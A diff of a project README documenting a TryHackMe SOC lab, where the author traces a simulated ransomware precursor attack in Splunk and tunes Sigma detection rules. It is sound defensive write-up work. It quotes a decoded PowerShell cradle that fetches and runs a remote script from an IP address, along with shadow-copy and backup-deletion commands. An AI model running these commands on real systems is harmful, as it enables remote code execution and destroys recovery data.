@@ -2,124 +2,175 @@
 
 ## Project Overview
 
-Hands-on SOC investigation and Detection Engineering project based on the **TryHackMe Critical Condition** room.
+This project documents a practical SOC investigation conducted through the TryHackMe **Critical Condition** lab.
 
-The scenario simulates a ransomware precursor attack against **Cedar Hollow Health Network (CHHN)**, where the WARD SPIDER eCrime group compromises an internet-facing VPN appliance and progressively moves through the organization's infrastructure.
+The scenario simulates a ransomware precursor attack against Cedar Hollow Health Network (CHHN), attributed to the WARD SPIDER eCrime group.
 
-Using **Splunk Enterprise**, I investigated Windows event logs, reconstructed the attack chain, identified suspicious activity, and improved Sigma detection rules within a simulated Detection-as-Code (DaC) environment.
+The investigation focused on analyzing security events in Splunk Enterprise, reconstructing the attack chain, identifying detection gaps and improving Sigma rules through a Detection-as-Code (DaC) workflow.
 
-The objective was to understand why the original detections failed, improve detection coverage, and validate the updated rules before deployment.
+The objective was to understand attacker behavior, investigate suspicious activity and develop more effective security detections.
 
-## Attack Scenario – WARD SPIDER
+---
 
-The investigation covered the following stages of the intrusion:
+## 1. Initial Access – VPN Appliance (PR #1)
 
-1. **Initial Access – VPN Exploitation (T1190):** Compromise of the `VPN-GW01` VPN gateway.
-2. **Discovery (T1087, T1018, T1082):** Domain enumeration, privileged account discovery, and identification of backup infrastructure.
-3. **Credential Access – DCSync (T1003.006):** Abuse of Active Directory replication permissions through the `svc_netgate` account.
-4. **Lateral Movement – SMBExec (T1021.002, T1569.002):** Remote execution against the backup server `BKP-CHHN01`.
-5. **Defense Evasion – Inhibit System Recovery (T1490):** Deletion of Shadow Copies and disabling of recovery mechanisms.
-6. **Mass Deployment Staging (T1569.002):** Preparation of remote service execution across multiple domain hosts.
+The investigation started with suspicious activity on `VPN-GW01`.
 
-The attack was interrupted during the deployment preparation phase, before the ransomware payload was executed.
+Using Splunk, I analyzed Sysmon Process Creation events and identified PowerShell execution spawned by:
 
-## Investigation & Technical Activities
+`C:\Program Files\NetGate\NetGateWorker.exe`
 
-### 1. Initial Access – VPN Appliance Investigation
+The suspicious command contained:
 
-- Investigated Sysmon Process Creation events on `VPN-GW01`.
-- Identified suspicious PowerShell execution spawned by `NetGateWorker.exe`.
-- Decoded an obfuscated Base64 PowerShell command.
-- Identified remote script retrieval using `Net.WebClient` from an external IP address.
-- Modified the initial Sigma rule to detect suspicious child processes spawned by the VPN appliance.
+- `-nop`: No PowerShell profile.
+- `-w hidden`: Hidden execution window.
+- `-enc`: Encoded PowerShell command.
+- `Net.WebClient`: Remote script retrieval.
 
-### 2. Credential Access – DCSync Investigation
+After decoding the Base64 command with CyberChef, I identified the following instruction:
 
-- Analyzed Windows Security Event ID `4662` on `DC-CHHN01`.
-- Identified `CHHN\svc_netgate` performing suspicious Active Directory replication operations.
-- Investigated the replication permissions associated with the following GUIDs:
-  - `1131f6aa-9c07-11d1-f79f-00c04fc2dcd2`
-  - `1131f6ad-9c07-11d1-f79f-00c04fc2dcd2`
-- Updated the Sigma detection rule to identify suspicious DCSync activity while excluding specified legitimate service accounts.
+`IEX (New-Object Net.WebClient).DownloadString('http://192.168.99.15/st2.ps1')`
 
-### 3. Lateral Movement – SMBExec Investigation
+This investigation helped me understand how a compromised VPN appliance can be abused to execute remote commands.
 
-- Investigated Windows System Event ID `7045`.
-- Identified a suspicious temporary service named `TVXR8F3K` on `BKP-CHHN01`.
-- Analyzed the service binary path and command line.
-- Identified characteristics consistent with Impacket-style SMBExec execution, including command wrappers, temporary batch files, and administrative share references.
-- Developed a Sigma rule to detect suspicious remote service creation.
+I subsequently modified the Sigma detection rule to identify suspicious child processes spawned by the NetGate appliance.
 
-## Detection Engineering – Detection-as-Code
+**Result:** All four PR #1 pipeline checks passed.
 
-Reviewed and modified detection rules submitted through pull requests in the simulated TSS Detection-as-Code repository.
+![VPN Investigation](splunk-vpn-powershell.png)
 
-| Pull Request | Detection | Result |
-|---|---|---|
-| PR #1 | VPN Appliance Suspicious Child Process | Updated and validated |
-| PR #2 | DCSync Credential Theft | Updated, validated and merged |
-| PR #3 | SMBExec Remote Service Execution | Detection rule developed |
-| PR #4 | Inhibit System Recovery | Attack technique investigated |
-| PR #5 | Mass Deployment Staging | Attack technique investigated |
+![PR1 Validation](pr1-validation.png)
 
-### Detection Validation Results
+---
 
-**PR #1 – VPN Detection**
-- Sigma Syntax Check: Passed
-- Converter: Passed
-- Environment Validation: 100% score, 3 true positives, 0 false positives
-- Automated Red Team Test: 3/3 bypass tests passed
-- Total: 4/4 checks passed
+## 2. Credential Access – DCSync (PR #2)
 
-**PR #2 – DCSync Detection**
-- Sigma Syntax Check: Passed
-- Converter: Passed
-- Environment Validation: 100% score, 1 true positive, 0 false positives
-- Automated Red Team Test: 3/3 bypass tests passed
-- Total: 4/4 checks passed
-- Pull request successfully merged.
+The second investigation focused on suspicious Active Directory replication activity.
+
+I analyzed Windows Security Event ID `4662` on `DC-CHHN01` and identified the account:
+
+`CHHN\svc_netgate`
+
+The event contained:
+
+- Access Mask: `0x100`
+- Object: `DC=chhn,DC=local`
+- DS-Replication-Get-Changes
+- DS-Replication-Get-Changes-All
+
+These indicators were consistent with a DCSync attack, where an account abuses directory replication permissions to retrieve domain credential information.
+
+I reviewed and modified the Sigma detection rule to identify suspicious replication activity while excluding specified legitimate service accounts.
+
+**Result:** All four PR #2 pipeline checks passed. The detection was successfully merged.
+
+![DCSync Investigation](splunk-dcsync-event.png)
+
+![PR2 Detection](pr2-merged.png)
+
+---
+
+## 3. Lateral Movement – SMBExec (PR #3)
+
+The next investigation focused on lateral movement towards the backup infrastructure.
+
+Using Splunk, I searched for Windows Event ID `7045`, which records service installation events.
+
+I identified a suspicious service:
+
+- Computer: `BKP-CHHN01`
+- Service Name: `TVXR8F3K`
+- Service Account: `LocalSystem`
+- Event ID: `7045`
+
+The service command line contained several suspicious characteristics:
+
+- `cmd.exe /Q /c`
+- `ADMIN$` administrative share reference
+- Temporary `execute.bat` script
+- Command execution followed by script deletion
+
+These indicators were consistent with Impacket-style SMBExec remote service execution.
+
+I used these findings to develop and tune the Sigma detection rule in PR #3, focusing on service creation, command wrappers, administrative shares and temporary scripts.
+
+![SMBExec Investigation](splunk-smbexec-service.png)
+
+---
+
+## 4. Defense Evasion – Inhibit System Recovery (PR #4)
+
+According to the incident report, the attacker continued by disabling recovery mechanisms on the backup server.
+
+The identified commands included:
+
+- `vssadmin delete shadows`
+- `wmic shadowcopy delete`
+- `wbadmin delete catalog`
+- `bcdedit /set recoveryenabled no`
+
+These actions are associated with MITRE ATT&CK **T1490 – Inhibit System Recovery**.
+
+This phase demonstrated why backup infrastructure is a critical target during ransomware attacks and why monitoring recovery-related commands is important.
+
+---
+
+## 5. Mass Deployment Staging (PR #5)
+
+The final stage involved preparing remote service execution across multiple domain systems.
+
+The incident report identified a suspicious service:
+
+- Service Name: `svchost32`
+- Service Path: `C:\Windows\Temp\svchost.exe`
+- Event ID: `7045`
+
+The same service and payload path appeared across multiple hosts, suggesting automated deployment rather than isolated activity.
+
+The attack was interrupted before the ransomware payload was executed.
+
+---
 
 ## Tools & Technologies
 
-- **SIEM:** Splunk Enterprise
-- **Query Language:** SPL (Search Processing Language)
-- **Detection Rules:** Sigma
-- **Detection Engineering:** Detection-as-Code (DaC)
-- **Log Analysis:** Windows Security Events, Sysmon
-- **Attack Framework:** MITRE ATT&CK
-- **Investigation Techniques:** Event Correlation, IOC Analysis, Attack Chain Reconstruction
-- **Version Control Workflow:** Git-based Pull Requests and Rule Validation
+| Category | Technology |
+|---|---|
+| SIEM | Splunk Enterprise |
+| Query Language | SPL |
+| Detection Rules | Sigma |
+| Detection Engineering | Detection-as-Code |
+| Threat Framework | MITRE ATT&CK |
+| Log Sources | Windows Security Events, Sysmon |
+| Investigation | Event Analysis, IOC Identification, Timeline Reconstruction |
+| Validation | Sigma Checks, Environment Validation, Red Team Tests |
 
-## Screenshots & Evidence
+## Key Skills & Learning Outcomes
 
-### Splunk – Service Enumeration
+- Investigating suspicious activity through Splunk searches.
+- Analyzing Windows Event IDs 1, 4662 and 7045.
+- Decoding and understanding suspicious PowerShell commands.
+- Identifying Active Directory DCSync behavior.
+- Recognizing SMBExec remote service execution patterns.
+- Developing and tuning Sigma detection rules.
+- Understanding false positives and legitimate service account exclusions.
+- Mapping attacker behavior to MITRE ATT&CK.
+- Working with pull requests and automated Detection-as-Code pipelines.
+- Understanding the importance of validating detections before deployment.
 
-![Splunk Service Enumeration](splunk-service-enumeration.png)
+## Project Status
 
-### Splunk – SMBExec Service Creation (Event ID 7045)
+**In Progress**
 
-![SMBExec Service Event](splunk-smbexec-event.png)
+- PR #1: Completed and validated.
+- PR #2: Completed, validated and merged.
+- PR #3: Detection development in progress.
+- PR #4: Pending.
+- PR #5: Pending.
 
-### PR #1 – VPN Detection Validation
+## Conclusion
 
-![PR1 VPN Detection Validation](pr1-vpn-validation.png)
+This project provided practical experience in SOC investigation and Detection Engineering.
 
-### PR #1 – Sigma Rule Modification
+It demonstrated that effective security monitoring requires more than searching for isolated indicators: it requires understanding attacker techniques, correlating events across different systems and developing detection logic that can distinguish malicious behavior from legitimate activity.
 
-![PR1 Sigma Rule Changes](pr1-sigma-rule.png)
-
-### PR #2 – DCSync Detection Successfully Merged
-
-![PR2 DCSync Detection](pr2-dcsync-merged.png)
-
-## Key Skills Demonstrated
-
-- SOC investigation and incident analysis
-- Splunk searches and SPL query development
-- Windows Event Log and Sysmon analysis
-- Active Directory security monitoring
-- MITRE ATT&CK mapping
-- Sigma detection rule development and tuning
-- Detection validation and false-positive reduction
-- Detection-as-Code and Git-based collaboration
-- Attack chain reconstruction and threat analysis
+The project also introduced me to a structured Detection-as-Code workflow, where Sigma rules are reviewed, tested and validated before deployment.
